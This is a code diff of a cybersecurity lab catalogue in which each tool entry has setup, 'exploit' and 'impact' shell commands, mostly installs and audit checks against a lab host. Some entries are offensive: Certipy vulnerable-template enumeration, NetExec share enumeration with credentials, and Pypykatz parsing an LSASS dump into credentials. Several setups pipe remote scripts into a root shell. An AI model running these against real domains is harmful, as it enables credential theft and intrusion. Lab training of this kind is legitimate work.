+              setup: "sudo apt update && (sudo apt install -y netexec || pipx install git+https://github.com/Pennyw0rth/NetExec.git)",
+              exploit: "nxc smb 10.10.10.10 -u lab_user -p 'LabPass!' --pass-pol",
+              impact: "nxc smb 10.10.10.10 -u lab_user -p 'LabPass!' --shares" },
             { id: 21, theater: 'black', code: "GHD", color: "#38b6ff", category: "BINARY REVERSE & CRYPTO", filter: "RECON", name: "21. Ghidra & Radare2 Reverse Lab",
-              setup: "# [INSTALLATION: Ghidra & Radare2 CLI]\nsudo apt update && sudo apt install -y ghidra radare2 binutils\nr2 -v && sha256sum /tmp/target.bin",
-              exploit: "# Disassembly & Function Xrefs (r2)\nreadelf -h /tmp/target.bin\nr2 -q -c 'aaa; afl; pdf @main' /tmp/target.bin",
-              impact: "# Security Mitigations Check\nchecksec --file=/tmp/target.bin 2>/dev/null || strings /tmp/target.bin | grep -E 'GLIBC|stack'" },
+              setup: "sudo apt-get update && sudo apt-get install -y ghidra radare2 binutils",
+              exploit: "r2 -q -c 'aaa; afl; pdf @main' /tmp/target.bin",
+              impact: "sha256sum /tmp/target.bin" },
             { id: 22, theater: 'black', code: "CRT", color: "#d000ff", category: "ACTIVE DIRECTORY & PROTOCOLS", filter: "EXPLOIT", name: "22. Certipy PKI & AD CS Audit",
-              setup: "# [INSTALLATION: Certipy-AD]\npipx install certipy-ad\ncertipy --version",
-              exploit: "# Enumerate Certificate Authorities & Templates\ncertipy find -u lab_user@lab.local -p 'LabPass!' -dc-ip 10.10.10.10 -vulnerable",
-              impact: "# Export Audit JSON & Review ACLs\ncertipy find -u lab_user@lab.local -p 'LabPass!' -dc-ip 10.10.10.10 -json\n# Harden templates & enforce EPA" },
+              setup: "pipx install certipy-ad",
+              exploit: "certipy find -u lab_user@lab.local -p 'LabPass!' -dc-ip 10.10.10.10 -vulnerable",
+              impact: "certipy --version" },
             { id: 23, theater: 'black', code: "PYK", color: "#ff5252", category: "BINARY REVERSE & CRYPTO", filter: "CRACK", name: "23. Pypykatz Dump Parser",
-              setup: "# [INSTALLATION: Pypykatz in Isolated Venv]\npython3 -m venv /opt/pypykatz && /opt/pypykatz/bin/pip install pypykatz\n/opt/pypykatz/bin/pypykatz --help | head -n 5",
-              exploit: "# Parse Sanitized Lab Minidump\n/opt/pypykatz/bin/pypykatz lsa minidump /tmp/lab_lsass.dmp -o /tmp/creds.json",
-              impact: "# Verify Credential Guard & Redact Output\nhead -n 20 /tmp/creds.json\nshred -u /tmp/lab_lsass.dmp" },
+              setup: "python3 -m venv /opt/pypykatz && /opt/pypykatz/bin/pip install pypykatz",
+              exploit: "/opt/pypykatz/bin/pypykatz lsa minidump /tmp/lab_lsass.dmp -o /tmp/creds.json",
+              impact: "head -n 20 /tmp/creds.json" },
             { id: 24, theater: 'white', code: "FLC", color: "#00ffaa", category: "RUNTIME & KERNEL DEFENSE", filter: "RECON", name: "24. Falco eBPF Runtime Guard",
-              setup: "# [INSTALLATION: Falco Modern eBPF Sensor]\ncurl -fsSL https://falco.org/repo/falcosecurity-packages.asc | sudo gpg --dearmor -o /usr/share/keyrings/falco-archive-keyring.gpg\nsudo apt update && sudo apt install -y falco\nsudo systemctl enable --now falco-modern-bpf",
-              exploit: "# Validate Rules & Stream Live Alerts\nsudo falco --validate /etc/falco/falco_rules.yaml\nsudo journalctl -u falco-modern-bpf -f",
-              impact: "# Syscall Drift & Policy Check\nsudo falco -M 10 -o json_output=true | head -n 15" },
+              setup: "curl -fsSL https://falco.org/repo/falcosecurity-packages.asc | sudo gpg --dearmor -o /usr/share/keyrings/falco-archive-keyring.gpg && sudo apt update && sudo apt install -y falco",
+              exploit: "sudo falco --validate /etc/falco/falco_rules.yaml",
+              impact: "sudo journalctl -u falco-modern-bpf -n 20" },
             { id: 25, theater: 'white', code: "VOL", color: "#00f2ff", category: "FORENSICS & TELEMETRY", filter: "RECON", name: "25. Volatility 3 Memory Forensics",
-              setup: "# [INSTALLATION: Volatility 3]\npipx install volatility3\nvol -h | head -n 5",
-              exploit: "# Process Tree & Network Socket Triage\nvol -f /tmp/mem.raw windows.pstree\nvol -f /tmp/mem.raw windows.netscan",
-              impact: "# Verify Image Hash & Suspicious Modules\nsha256sum /tmp/mem.raw\nvol -f /tmp/mem.raw linux.lsmod" },
+              setup: "sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install volatility3 || (sudo mkdir -p /opt/vol3 && sudo chown -R $USER:$USER /opt/vol3 && python3 -m venv /opt/vol3/.venv && /opt/vol3/.venv/bin/pip install -q volatility3))",
+              exploit: "vol -f /tmp/mem.raw windows.pstree",
+              impact: "sha256sum /tmp/mem.raw" },
             { id: 26, theater: 'white', code: "WZH", color: "#aaff00", category: "FORENSICS & TELEMETRY", filter: "LATERAL", name: "26. Wazuh Agent & FIM Audit",
-              setup: "# [INSTALLATION: Wazuh Agent]\ncurl -s https://packages.wazuh.com/key/GPG-KEY-WAZUH | sudo gpg --dearmor -o /usr/share/keyrings/wazuh.gpg\nsudo apt update && sudo WAZUH_MANAGER='10.10.10.5' apt install -y wazuh-agent\nsudo systemctl enable --now wazuh-agent",
-              exploit: "# Agent Control & Syscheck Trigger\nsudo /var/ossec/bin/agent_control -l\nsudo /var/ossec/bin/wazuh-control status",
-              impact: "# Tail Active Alerts & FIM Diffs\nsudo tail -n 30 /var/ossec/logs/alerts/alerts.json" },
+              setup: "curl -fsSL https://packages.wazuh.com/key/GPG-KEY-WAZUH | sudo gpg --dearmor -o /usr/share/keyrings/wazuh.gpg && sudo apt update && sudo WAZUH_MANAGER='10.10.10.5' apt install -y wazuh-agent",
+              exploit: "sudo /var/ossec/bin/wazuh-control status",
+              impact: "sudo tail -n 30 /var/ossec/logs/alerts/alerts.json" },
             { id: 27, theater: 'white', code: "ZEK", color: "#c77dff", category: "RUNTIME & KERNEL DEFENSE", filter: "RECON", name: "27. Zeek Network Telemetry",
-              setup: "# [INSTALLATION: Zeek Network Monitor]\nsudo apt update && sudo apt install -y zeek\nzeek --version",
-              exploit: "# Analyze PCAP or Live Interface\nzeek -r /tmp/capture.pcap -C Log::default_logdir=/tmp/zeek_logs\nls -la /tmp/zeek_logs",
-              impact: "# Hunt DNS & TLS Anomalies\ncat /tmp/zeek_logs/conn.log | zeek-cut id.orig_h id.resp_h proto service duration | head -n 20" }
-,
-            { id: 28, theater: 'red', code: "SUB", color: "#ff2a51", category: "SURFACE INVENTORY", filter: "RECON", name: "28. Subfinder Passive Enum", setup: "sudo apt update && sudo apt install -y subfinder || (command -v go >/dev/null || sudo apt install -y golang-go; go install -v github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest)", exploit: "subfinder -d lab.local -silent | head -n 20", impact: "wc -l /tmp/subs.txt" },
-            { id: 29, theater: 'red', code: "AMA", color: "#ff2a51", category: "SURFACE INVENTORY", filter: "RECON", name: "29. Amass Scope Check", setup: "sudo apt update && sudo apt install -y amass || (command -v go >/dev/null || sudo apt install -y golang-go; go install -v github.com/owasp-amass/amass/v4/...@master)", exploit: "amass enum -passive -d lab.local", impact: "sort -u /tmp/amass.txt" },
-            { id: 30, theater: 'red', code: "BHD", color: "#ff2a51", category: "IDENTITY & SMB AUDIT", filter: "EXPLOIT", name: "30. BloodHound ACL Review", setup: "command -v pipx >/dev/null || sudo apt install -y pipx; pipx install bloodhound-ce-python || pip install --break-system-packages bloodhound-ce-python", exploit: "bloodhound-python -d lab.local -c DCOnly", impact: "ls -la *bloodhound*.zip" },
-            { id: 31, theater: 'red', code: "CHS", color: "#ff2a51", category: "ROUTING & PIVOT AUDIT", filter: "LATERAL", name: "31. Chisel Tunnel Check", setup: "sudo apt update && sudo apt install -y chisel || curl -fsSL https://i.jpillora.com/chisel! | bash", exploit: "chisel --version", impact: "ss -tnp | grep 8080" },
-            { id: 32, theater: 'red', code: "PRW", color: "#ff2a51", category: "CLOUD POSTURE", filter: "RECON", name: "32. Prowler IAM Audit", setup: "command -v pipx >/dev/null || sudo apt install -y pipx; pipx install prowler || (python3 -m venv /opt/prowler && /opt/prowler/bin/pip install prowler)", exploit: "prowler aws --services iam --check-only", impact: "ls -la /tmp/prowler" },
-            { id: 33, theater: 'black', code: "KBR", color: "#ff9100", category: "AUTH & LOCKOUT AUDIT", filter: "CRACK", name: "33. Kerbrute Realm Check", setup: "sudo apt update && sudo apt install -y kerbrute || (command -v go >/dev/null || sudo apt install -y golang-go; go install github.com/ropnop/kerbrute@latest; export PATH=\"$PATH:$(go env GOPATH)/bin\")", exploit: "kerbrute version", impact: "journalctl -u krb5kdc -n 10" },
-            { id: 34, theater: 'black', code: "OPH", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "34. Ophcrack Table Audit", setup: "sudo apt update && sudo apt install -y ophcrack-cli ophcrack || echo \"[FALLBACK] Download Ophcrack tables/deb from SourceForge or use hashcat mode 1000\"", exploit: "ophcrack -h | head -n 5", impact: "testparm -s | grep -i lm" },
-            { id: 35, theater: 'black', code: "OBJ", color: "#ff9100", category: "BINARY ANALYSIS", filter: "RECON", name: "35. Objdump Section Audit", setup: "sudo apt install -y binutils", exploit: "objdump -h /tmp/target.bin", impact: "sha256sum /tmp/target.bin" },
-            { id: 36, theater: 'white', code: "TET", color: "#00f2ff", category: "RUNTIME DEFENSE", filter: "RECON", name: "36. Tetragon Policy Check", setup: "command -v tetra >/dev/null || curl -s https://raw.githubusercontent.com/cilium/tetragon/main/install.sh | sudo bash", exploit: "tetra status", impact: "kubectl get tracingpolicies" },
-            { id: 37, theater: 'white', code: "TSK", color: "#00f2ff", category: "MEMORY FORENSICS", filter: "RECON", name: "37. SleuthKit Fls Audit", setup: "sudo apt install -y sleuthkit", exploit: "fls -r -p /tmp/disk.img | head -n 20", impact: "sha256sum /tmp/disk.img" },
-            { id: 38, theater: 'red', code: "DNX", color: "#ff2a51", category: "SURFACE INVENTORY", filter: "RECON", name: "38. Dnsx Record Check", setup: "sudo apt update && sudo apt install -y dnsx || (command -v go >/dev/null || sudo apt install -y golang-go; go install -v github.com/projectdiscovery/dnsx/cmd/dnsx@latest)", exploit: "echo lab.local | dnsx -resp -silent", impact: "dig +short lab.local" },
-            { id: 39, theater: 'red', code: "PNG", color: "#ff2a51", category: "IDENTITY & SMB AUDIT", filter: "EXPLOIT", name: "39. PingCastle Report Check", setup: "mkdir -p /opt/ad-audit", exploit: "ls -la /opt/ad-audit", impact: "cat /opt/ad-audit/summary.txt" },
-            { id: 40, theater: 'red', code: "SSH", color: "#ff2a51", category: "ROUTING & PIVOT AUDIT", filter: "LATERAL", name: "40. OpenSSH Audit", setup: "sudo apt install -y openssh-client", exploit: "ssh -V", impact: "ss -tnp | grep 22" },
-            { id: 41, theater: 'red', code: "SCT", color: "#ff2a51", category: "CLOUD POSTURE", filter: "RECON", name: "41. ScoutSuite Check", setup: "pip install scoutsuite", exploit: "scout --version", impact: "ls -la /tmp/scout" },
-            { id: 42, theater: 'red', code: "TRV", color: "#ff2a51", category: "CONTAINER HARDENING", filter: "LATERAL", name: "42. Trivy Image Audit", setup: "sudo apt update && sudo apt install -y trivy || curl -sfL https://raw.githubusercontent.com/aquasecurity/trivy/main/contrib/install.sh | sudo sh -s -- -b /usr/local/bin", exploit: "trivy image --severity HIGH alpine:latest", impact: "docker images --digests" },
-            { id: 43, theater: 'black', code: "FLK", color: "#ff9100", category: "AUTH & LOCKOUT AUDIT", filter: "CRACK", name: "43. Faillock Counter Check", setup: "sudo apt install -y libpam-modules", exploit: "faillock --user lab_user", impact: "grep deny /etc/security/faillock.conf" },
-            { id: 44, theater: 'black', code: "ARG", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "44. Argon2 Benchmark", setup: "sudo apt update && sudo apt install -y argon2 || sudo apt install -y cryptsetup-bin", exploit: "echo test | argon2 salt -id -t 2 -m 15 -p 2", impact: "argon2 --help | head -n 3" },
-            { id: 45, theater: 'black', code: "RDF", color: "#ff9100", category: "BINARY ANALYSIS", filter: "RECON", name: "45. Readelf Header Check", setup: "sudo apt install -y binutils", exploit: "readelf -d /tmp/target.bin", impact: "checksec --file=/tmp/target.bin" },
-            { id: 46, theater: 'black', code: "OSSL", color: "#ff9100", category: "PKI GOVERNANCE", filter: "EXPLOIT", name: "46. OpenSSL Chain Check", setup: "sudo apt install -y openssl", exploit: "openssl s_client -connect lab.local:443 </dev/null", impact: "openssl version" },
-            { id: 47, theater: 'black', code: "JWT", color: "#ff9100", category: "TOKEN HYGIENE", filter: "EXPLOIT", name: "47. JQ Token Inspect", setup: "sudo apt install -y jq", exploit: "echo '{}' | jq .", impact: "date -u" },
-            { id: 48, theater: 'white', code: "BPF", color: "#00f2ff", category: "RUNTIME DEFENSE", filter: "RECON", name: "48. Bpftool Program Check", setup: "sudo apt install -y bpftool", exploit: "sudo bpftool prog list | head -n 15", impact: "sudo bpftool net list" },
-            { id: 49, theater: 'white', code: "YAR", color: "#00f2ff", category: "MEMORY FORENSICS", filter: "RECON", name: "49. YARA Baseline Scan", setup: "sudo apt install -y yara", exploit: "yara -v", impact: "sha256sum /tmp/mem.dump" },
-            { id: 50, theater: 'white', code: "SGM", color: "#00f2ff", category: "DETECTION ENGINEERING", filter: "RECON", name: "50. Sigma Rule Check", setup: "command -v pipx >/dev/null || sudo apt install -y pipx; pipx install sigma-cli || pip install --break-system-packages sigma-cli", exploit: "sigma --version", impact: "ls -la /opt/rules/sigma" },
-            { id: 51, theater: 'white', code: "SUR", color: "#00f2ff", category: "NETWORK TELEMETRY", filter: "RECON", name: "51. Suricata Config Test", setup: "sudo apt install -y suricata", exploit: "sudo suricata -T -c /etc/suricata/suricata.yaml", impact: "tail -n 10 /var/log/suricata/eve.json" },
-            { id: 52, theater: 'white', code: "SYF", color: "#00f2ff", category: "CONTAINER HARDENING", filter: "LATERAL", name: "52. Syft SBOM Export", setup: "sudo apt update && sudo apt install -y syft || curl -sSfL https://raw.githubusercontent.com/anchore/syft/main/install.sh | sh -s -- -b /usr/local/bin", exploit: "syft alpine:latest -o table | head -n 15", impact: "syft --version" },
-            { id: 53, theater: 'red', code: "HTX", color: "#ff2a51", category: "SURFACE INVENTORY", filter: "RECON", name: "53. Httpx Status Audit", setup: "sudo apt update && sudo apt install -y httpx-toolkit || (command -v go >/dev/null || sudo apt install -y golang-go; go install -v github.com/projectdiscovery/httpx/cmd/httpx@latest)", exploit: "echo https://lab.local | httpx -sc -silent", impact: "curl -sI https://lab.local | head -n 5" },
-            { id: 54, theater: 'red', code: "KRB", color: "#ff2a51", category: "IDENTITY & SMB AUDIT", filter: "EXPLOIT", name: "54. Krb5 Conf Check", setup: "sudo apt install -y krb5-user", exploit: "cat /etc/krb5.conf | head -n 15", impact: "klist 2>/dev/null || true" },
-            { id: 55, theater: 'red', code: "UFW", color: "#ff2a51", category: "ROUTING & PIVOT AUDIT", filter: "LATERAL", name: "55. UFW Policy Check", setup: "sudo apt install -y ufw", exploit: "sudo ufw status verbose", impact: "sudo ufw status numbered" },
-            { id: 56, theater: 'red', code: "AWS", color: "#ff2a51", category: "CLOUD POSTURE", filter: "RECON", name: "56. IAM Access Audit", setup: "sudo apt install -y awscli", exploit: "aws --version", impact: "aws sts get-caller-identity 2>/dev/null || true" },
-            { id: 57, theater: 'red', code: "DBN", color: "#ff2a51", category: "CONTAINER HARDENING", filter: "LATERAL", name: "57. Docker Info Audit", setup: "sudo apt install -y docker.io", exploit: "docker info --format '{{.SecurityOptions}}'", impact: "docker ps --format '{{.Names}}'" },
-            { id: 58, theater: 'black', code: "SSHD", color: "#ff9100", category: "AUTH & LOCKOUT AUDIT", filter: "CRACK", name: "58. SSHD Cipher Audit", setup: "sudo apt install -y openssh-server", exploit: "sudo sshd -T | grep ciphers", impact: "sudo sshd -t" },
-            { id: 59, theater: 'black', code: "BCR", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "59. Hash Prefix Check", setup: "sudo apt install -y coreutils", exploit: "head -n 3 /tmp/hashes.txt", impact: "wc -l /tmp/hashes.txt" },
-            { id: 60, theater: 'black', code: "STR", color: "#ff9100", category: "BINARY ANALYSIS", filter: "RECON", name: "60. Strings Triage", setup: "sudo apt install -y binutils", exploit: "strings -n 8 /tmp/target.bin | head -n 15", impact: "file /tmp/target.bin" },
-            { id: 61, theater: 'black', code: "CRL", color: "#ff9100", category: "PKI GOVERNANCE", filter: "EXPLOIT", name: "61. CRL Date Check", setup: "sudo apt install -y openssl", exploit: "openssl crl -in /etc/ssl/crl.pem -noout -nextupdate 2>/dev/null || true", impact: "ls -la /etc/ssl/certs | head -n 10" },
-            { id: 62, theater: 'black', code: "CORS", color: "#ff9100", category: "TOKEN HYGIENE", filter: "EXPLOIT", name: "62. CORS Header Check", setup: "sudo apt install -y curl", exploit: "curl -sI https://lab.local | grep -i access-control", impact: "curl -sI https://lab.local | head -n 5" },
-            { id: 63, theater: 'white', code: "AUD", color: "#00f2ff", category: "RUNTIME DEFENSE", filter: "RECON", name: "63. Auditctl Rules Check", setup: "sudo apt install -y auditd", exploit: "sudo auditctl -l", impact: "sudo auditctl -s" },
-            { id: 64, theater: 'white', code: "IMG", color: "#00f2ff", category: "MEMORY FORENSICS", filter: "RECON", name: "64. Disk Image Check", setup: "sudo apt install -y file", exploit: "file /tmp/disk.img", impact: "sha256sum /tmp/disk.img" },
-            { id: 65, theater: 'white', code: "JRN", color: "#00f2ff", category: "DETECTION ENGINEERING", filter: "RECON", name: "65. Journald Auth Check", setup: "sudo apt install -y systemd", exploit: "journalctl -u ssh -n 10 --no-pager", impact: "systemctl is-active systemd-journald" },
-            { id: 66, theater: 'white', code: "TCP", color: "#00f2ff", category: "NETWORK TELEMETRY", filter: "RECON", name: "66. Tcpdump Cap Check", setup: "sudo apt install -y tcpdump", exploit: "tcpdump --version | head -n 2", impact: "ip -br link" },
-            { id: 67, theater: 'white', code: "CSG", color: "#00f2ff", category: "CONTAINER HARDENING", filter: "LATERAL", name: "67. Cosign Version Check", setup: "sudo apt update && sudo apt install -y cosign || (command -v go >/dev/null || sudo apt install -y golang-go; go install github.com/sigstore/cosign/v2/cmd/cosign@latest)", exploit: "cosign version", impact: "ls -la /opt/cosign.pub 2>/dev/null || true" },
-            { id: 68, theater: 'red', code: "NBU", color: "#ff2a51", category: "SURFACE INVENTORY", filter: "RECON", name: "68. Naabu Port Check", setup: "sudo apt update && sudo apt install -y naabu || sudo apt install -y libpcap-dev && go install -v github.com/projectdiscovery/naabu/v2/cmd/naabu@latest", exploit: "naabu -version", impact: "ss -tulnp" },
-            { id: 69, theater: 'red', code: "LDP", color: "#ff2a51", category: "IDENTITY & SMB AUDIT", filter: "EXPLOIT", name: "69. LDAP Base Check", setup: "sudo apt install -y ldap-utils", exploit: "ldapsearch -x -H ldap://10.10.10.10 -s base 2>/dev/null || true", impact: "ss -tnp | grep 636" },
-            { id: 70, theater: 'red', code: "PXC", color: "#ff2a51", category: "ROUTING & PIVOT AUDIT", filter: "LATERAL", name: "70. Proxychains Conf", setup: "sudo apt update && sudo apt install -y proxychains4 || sudo apt install -y proxychains", exploit: "tail -n 10 /etc/proxychains4.conf", impact: "which proxychains4" },
-            { id: 71, theater: 'red', code: "IAM", color: "#ff2a51", category: "CLOUD POSTURE", filter: "RECON", name: "71. IAM Roles Check", setup: "sudo apt install -y awscli", exploit: "aws iam list-roles --max-items 5 2>/dev/null || true", impact: "date -u" },
-            { id: 72, theater: 'red', code: "KUB", color: "#ff2a51", category: "CONTAINER HARDENING", filter: "LATERAL", name: "72. Kubectl Auth Check", setup: "sudo apt update && sudo apt install -y kubectl || curl -LO \"https://dl.k8s.io/release/$(curl -Ls https://dl.k8s.io/release/stable.txt)/bin/linux/amd64/kubectl\" && sudo install -o root -g root -m 0755 kubectl /usr/local/bin/kubectl", exploit: "kubectl auth can-i --list 2>/dev/null || true", impact: "kubectl version --client --short 2>/dev/null || true" },
-            { id: 73, theater: 'black', code: "SUD", color: "#ff9100", category: "AUTH & LOCKOUT AUDIT", filter: "CRACK", name: "73. Sudoers Syntax Check", setup: "sudo apt install -y sudo", exploit: "sudo visudo -c", impact: "ls -la /etc/sudoers.d" },
-            { id: 74, theater: 'black', code: "SHD", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "74. Shadow Mode Check", setup: "sudo apt install -y coreutils", exploit: "stat -c '%a %n' /etc/passwd /etc/shadow", impact: "id" },
-            { id: 75, theater: 'black', code: "R2", color: "#ff9100", category: "BINARY ANALYSIS", filter: "RECON", name: "75. Radare2 Info Check", setup: "sudo apt install -y radare2", exploit: "r2 -v | head -n 1", impact: "sha256sum /tmp/target.bin" },
-            { id: 76, theater: 'black', code: "CAC", color: "#ff9100", category: "PKI GOVERNANCE", filter: "EXPLOIT", name: "76. CA Store Check", setup: "sudo apt install -y ca-certificates", exploit: "ls /usr/local/share/ca-certificates", impact: "sudo update-ca-certificates --fresh 2>/dev/null || true" },
-            { id: 77, theater: 'black', code: "RLM", color: "#ff9100", category: "TOKEN HYGIENE", filter: "EXPLOIT", name: "77. Rate Header Check", setup: "sudo apt install -y curl", exploit: "curl -sI https://lab.local | grep -iE 'ratelimit|retry-after'", impact: "curl -sI https://lab.local | head -n 3" }
+              setup: "sudo apt-get update && sudo apt-get install -y zeek",
+              exploit: "zeek -r /tmp/capture.pcap -C Log::default_logdir=/tmp/zeek_logs",
+              impact: "ls -la /tmp/zeek_logs" },
+            { id: 28, theater: 'red', code: "SUB", color: "#ff2a51", category: "SURFACE INVENTORY", filter: "RECON", name: "28. Subfinder Passive Enum",
+              setup: `sudo apt-get update && (sudo apt-get install -y subfinder || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install -v github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest)) && ${GO_PATH_ENSURE}`,
+              exploit: "subfinder -d lab.local -silent | head -n 20", impact: "wc -l /tmp/subs.txt" },
+            { id: 29, theater: 'red', code: "AMA", color: "#ff2a51", category: "SURFACE INVENTORY", filter: "RECON", name: "29. Amass Scope Check",
+              setup: `sudo apt-get update && (sudo apt-get install -y amass || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install -v github.com/owasp-amass/amass/v4/...@master)) && ${GO_PATH_ENSURE}`,
+              exploit: "amass enum -passive -d lab.local", impact: "sort -u /tmp/amass.txt" },
+            { id: 30, theater: 'red', code: "BHD", color: "#ff2a51", category: "IDENTITY & SMB AUDIT", filter: "EXPLOIT", name: "30. BloodHound ACL Review",
+              setup: "sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install bloodhound-ce-python || (sudo mkdir -p /opt/bh && sudo chown -R $USER:$USER /opt/bh && python3 -m venv /opt/bh/.venv && /opt/bh/.venv/bin/pip install -q bloodhound-ce-python))",
+              exploit: "bloodhound-python -d lab.local -c DCOnly", impact: "ls -la *bloodhound*.zip 2>/dev/null || true" },
+            { id: 31, theater: 'red', code: "CHS", color: "#ff2a51", category: "ROUTING & PIVOT AUDIT", filter: "LATERAL", name: "31. Chisel Tunnel Check",
+              setup: `sudo apt-get update && (sudo apt-get install -y chisel || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install github.com/jpillora/chisel@latest)) && ${GO_PATH_ENSURE}`,
+              exploit: "chisel --version", impact: "ss -tnp | grep 8080 || true" },
+            { id: 32, theater: 'red', code: "PRW", color: "#ff2a51", category: "CLOUD POSTURE", filter: "RECON", name: "32. Prowler IAM Audit",
+              setup: "sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install prowler || (sudo mkdir -p /opt/prowler && sudo chown -R $USER:$USER /opt/prowler && python3 -m venv /opt/prowler/.venv && /opt/prowler/.venv/bin/pip install -q prowler))",
+              exploit: "prowler aws --services iam --check-only", impact: "ls -la /tmp/prowler 2>/dev/null || true" },
+            { id: 33, theater: 'black', code: "KBR", color: "#ff9100", category: "AUTH & LOCKOUT AUDIT", filter: "CRACK", name: "33. Kerbrute Realm Check",
+              setup: `sudo apt-get update && (sudo apt-get install -y kerbrute || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install github.com/ropnop/kerbrute@latest)) && ${GO_PATH_ENSURE}`,
+              exploit: "kerbrute version", impact: "journalctl -u krb5kdc -n 10 2>/dev/null || true" },
+            { id: 34, theater: 'black', code: "OPH", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "34. Ophcrack Table Audit",
+              setup: "sudo apt-get update && sudo apt-get install -y ophcrack-cli ophcrack || echo '[FALLBACK] Use hashcat mode 1000'",
+              exploit: "ophcrack -h 2>&1 | head -n 5", impact: "testparm -s 2>/dev/null | grep -i lm || true" },
+            { id: 35, theater: 'black', code: "OBJ", color: "#ff9100", category: "BINARY ANALYSIS", filter: "RECON", name: "35. Objdump Section Audit", setup: "sudo apt-get update && sudo apt-get install -y binutils", exploit: "objdump -h /tmp/target.bin", impact: "sha256sum /tmp/target.bin" },
+            { id: 36, theater: 'white', code: "TET", color: "#00f2ff", category: "RUNTIME DEFENSE", filter: "RECON", name: "36. Tetragon Policy Check", setup: "command -v tetra >/dev/null || curl -fsSL https://raw.githubusercontent.com/cilium/tetragon/main/install.sh | sudo bash", exploit: "tetra status", impact: "kubectl get tracingpolicies 2>/dev/null || true" },
+            { id: 37, theater: 'white', code: "TSK", color: "#00f2ff", category: "MEMORY FORENSICS", filter: "RECON", name: "37. SleuthKit Fls Audit", setup: "sudo apt-get update && sudo apt-get install -y sleuthkit", exploit: "fls -r -p /tmp/disk.img | head -n 20", impact: "sha256sum /tmp/disk.img" },
+            { id: 38, theater: 'red', code: "DNX", color: "#ff2a51", category: "SURFACE INVENTORY", filter: "RECON", name: "38. Dnsx Record Check",
+              setup: `sudo apt-get update && (sudo apt-get install -y dnsx || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install -v github.com/projectdiscovery/dnsx/cmd/dnsx@latest)) && ${GO_PATH_ENSURE}`,
+              exploit: "echo lab.local | dnsx -resp -silent", impact: "dig +short lab.local" },
+            { id: 39, theater: 'red', code: "PNG", color: "#ff2a51", category: "IDENTITY & SMB AUDIT", filter: "EXPLOIT", name: "39. PingCastle Report Check", setup: "mkdir -p /opt/ad-audit", exploit: "ls -la /opt/ad-audit", impact: "cat /opt/ad-audit/summary.txt 2>/dev/null || true" },
+            { id: 40, theater: 'red', code: "SSH", color: "#ff2a51", category: "ROUTING & PIVOT AUDIT", filter: "LATERAL", name: "40. OpenSSH Audit", setup: "sudo apt-get update && sudo apt-get install -y openssh-client", exploit: "ssh -V", impact: "ss -tnp | grep 22 || true" },
+            { id: 41, theater: 'red', code: "SCT", color: "#ff2a51", category: "CLOUD POSTURE", filter: "RECON", name: "41. ScoutSuite Check", setup: "sudo apt-get update && sudo apt-get install -y python3-venv && sudo mkdir -p /opt/scout && sudo chown -R $USER:$USER /opt/scout && python3 -m venv /opt/scout/.venv && /opt/scout/.venv/bin/pip install -q scoutsuite", exploit: "/opt/scout/.venv/bin/scout --version", impact: "ls -la /tmp/scout 2>/dev/null || true" },
+            { id: 42, theater: 'red', code: "TRV", color: "#ff2a51", category: "CONTAINER HARDENING", filter: "LATERAL", name: "42. Trivy Image Audit", setup: "sudo apt-get update && (sudo apt-get install -y trivy || (curl -sfL https://raw.githubusercontent.com/aquasecurity/trivy/main/contrib/install.sh | sudo sh -s -- -b /usr/local/bin))", exploit: "trivy image --severity HIGH alpine:latest", impact: "docker images --digests 2>/dev/null || true" },
+            { id: 43, theater: 'black', code: "FLK", color: "#ff9100", category: "AUTH & LOCKOUT AUDIT", filter: "CRACK", name: "43. Faillock Counter Check", setup: "sudo apt-get update && sudo apt-get install -y libpam-modules", exploit: "faillock --user lab_user", impact: "grep deny /etc/security/faillock.conf" },
+            { id: 44, theater: 'black', code: "ARG", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "44. Argon2 Benchmark", setup: "sudo apt-get update && (sudo apt-get install -y argon2 || sudo apt-get install -y cryptsetup-bin)", exploit: "echo test | argon2 salt -id -t 2 -m 15 -p 2", impact: "argon2 --help 2>&1 | head -n 3" },
+            { id: 45, theater: 'black', code: "RDF", color: "#ff9100", category: "BINARY ANALYSIS", filter: "RECON", name: "45. Readelf Header Check", setup: "sudo apt-get update && sudo apt-get install -y binutils", exploit: "readelf -d /tmp/target.bin", impact: "readelf -h /tmp/target.bin" },
+            { id: 46, theater: 'black', code: "OSSL", color: "#ff9100", category: "PKI GOVERNANCE", filter: "EXPLOIT", name: "46. OpenSSL Chain Check", setup: "sudo apt-get update && sudo apt-get install -y openssl", exploit: "openssl s_client -connect lab.local:443 </dev/null", impact: "openssl version" },
+            { id: 47, theater: 'black', code: "JWT", color: "#ff9100", category: "TOKEN HYGIENE", filter: "EXPLOIT", name: "47. JQ Token Inspect", setup: "sudo apt-get update && sudo apt-get install -y jq", exploit: "echo '{}' | jq .", impact: "date -u" },
+            { id: 48, theater: 'white', code: "BPF", color: "#00f2ff", category: "RUNTIME DEFENSE", filter: "RECON", name: "48. Bpftool Program Check", setup: "sudo apt-get update && sudo apt-get install -y bpftool", exploit: "sudo bpftool prog list | head -n 15", impact: "sudo bpftool net list" },
+            { id: 49, theater: 'white', code: "YAR", color: "#00f2ff", category: "MEMORY FORENSICS", filter: "RECON", name: "49. YARA Baseline Scan", setup: "sudo apt-get update && sudo apt-get install -y yara", exploit: "yara -v", impact: "sha256sum /tmp/mem.dump" },
